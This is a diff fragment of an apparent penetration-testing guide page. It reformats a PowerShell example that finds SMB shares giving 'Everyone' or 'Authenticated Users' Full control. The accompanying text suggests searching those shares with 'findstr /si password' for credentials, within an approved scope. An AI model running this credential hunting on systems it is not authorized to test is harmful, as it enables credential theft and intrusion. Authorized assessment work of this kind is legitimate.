-<li><strong>Example:</strong> <code>Get-SmbShare -Special $false | Where-Object { (Get-SmbShareAccess -Name $_.Name) | Where-Object { $_.AccountName -match 'Everyone|Authenticated Users' -and $_.AccessRight -eq 'Full' } }</code></li>
+<li><strong>Example:</strong>
+  <div class="highlight"><pre><span></span><code><span class="nb">Get-SmbShare</span> <span class="n">-Special</span> <span class="nv">$false</span> <span class="p">|</span> <span class="nb">Where-Object</span> <span class="p">{</span> <span class="p">(</span><span class="nb">Get-SmbShareAccess</span> <span class="n">-Name</span> <span class="nv">$_</span><span class="p">.</span><span class="n">Name</span><span class="p">)</span> <span class="p">|</span> <span class="nb">Where-Object</span> <span class="p">{</span> <span class="nv">$_</span><span class="p">.</span><span class="n">AccountName</span> <span class="o">-match</span> <span class="s1">'Everyone|Authenticated Users'</span> <span class="o">-and</span> <span class="nv">$_</span><span class="p">.</span><span class="n">AccessRight</span> <span class="o">-eq</span> <span class="s1">'Full'</span> <span class="p">}</span> <span class="p">}</span>
+</code></pre></div></li>
 <li><strong>Explain:</strong> Flags shares where <code>Everyone</code> or <code>Authenticated Users</code> has <code>Full</code> control - a common and serious misconfiguration. Once you find a promising share, use <code>findstr /si password</code> (Section 5) or manual browsing to look for credentials or sensitive data; don't exfiltrate anything outside your approved scope.</li>
 </ul>
 
